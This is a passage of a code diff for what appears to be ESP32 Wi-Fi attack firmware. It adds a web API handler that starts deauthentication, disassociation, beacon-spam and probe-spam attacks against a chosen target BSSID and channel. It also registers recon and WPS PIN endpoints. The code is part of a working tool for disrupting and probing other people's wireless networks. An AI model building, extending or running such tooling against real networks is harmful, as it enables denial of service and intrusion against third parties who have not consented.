+    if(!strcmp(mode,"deauth")) cfg.mode=ACT_DEAUTH; else if(!strcmp(mode,"disassoc")) cfg.mode=ACT_DISASSOC; else if(!strcmp(mode,"beacon")) cfg.mode=ACT_BEACON_SPAM; else if(!strcmp(mode,"probe")) cfg.mode=ACT_PROBE_SPAM; else { app_log("web: active bad mode '%s'", mode); return httpd_resp_send_err(req,400,"bad mode"); }
+    cfg.channel = (uint8_t)atoi(ch);
+    if (cfg.channel < 1 || cfg.channel > 14) cfg.channel = 1;
+    cfg.duration_sec = atoi(dur);
+    if (str_to_bssid(bssid,cfg.bssid)) cfg.has_bssid = true;
+    strncpy(cfg.ssid, ssid, sizeof(cfg.ssid)-1);
+    cfg.random_ssid = (!strcmp(rnd,"1") || !strcmp(rnd,"true") || !strcmp(rnd,"on"));
+    if (ssid[0] && !qget(req,"random",rnd,sizeof(rnd))) cfg.random_ssid = false; /* custom ssid => fixed unless asked */
+    /* for deauth/disassoc use selected target if no bssid */
+    if ((cfg.mode==ACT_DEAUTH || cfg.mode==ACT_DISASSOC) && !cfg.has_bssid) {
+        app_state_t *st = app_state_get();
+        if (st->has_target) { memcpy(cfg.bssid, st->target_bssid, 6); cfg.has_bssid=true; if(cfg.channel==1 && st->channel) cfg.channel = st->channel; }
+    }
+    if ((cfg.mode==ACT_DEAUTH || cfg.mode==ACT_DISASSOC) && !cfg.has_bssid) { return httpd_resp_send_err(req,400,"target/bssid required"); }
+    app_log("web: active start mode=%s ch=%u bssid=%s dur=%d ssid='%s'", mode,cfg.channel,bssid[0]?bssid:"(none)",cfg.duration_sec,cfg.ssid);
+    esp_err_t err=active_start_cfg(&cfg);
     if(err!=ESP_OK) app_log("web: active start failed: %s", esp_err_to_name(err));
     return httpd_resp_sendstr(req, err==ESP_OK?"ok":"busy/err");
 }
@@ -293,6 +440,9 @@ static httpd_uri_t routes[] = {
     { .uri="/api/scan_results", .method=HTTP_GET, .handler=scan_results_get },
     { .uri="/api/select", .method=HTTP_POST, .handler=select_post },
     { .uri="/api/select", .method=HTTP_GET, .handler=select_post },
+    { .uri="/api/recon_clear", .method=HTTP_POST, .handler=recon_clear_post },
+    { .uri="/api/recon_clear", .method=HTTP_GET, .handler=recon_clear_post },
+    { .uri="/api/wps_pins", .method=HTTP_GET, .handler=wps_pins_get },
     { .uri="/api/sniff", .method=HTTP_POST, .handler=sniff_post },
     { .uri="/api/sniff", .method=HTTP_GET, .handler=sniff_post },
     { .uri="/api/sniff_stop", .method=HTTP_POST, .handler=sniff_stop_post },
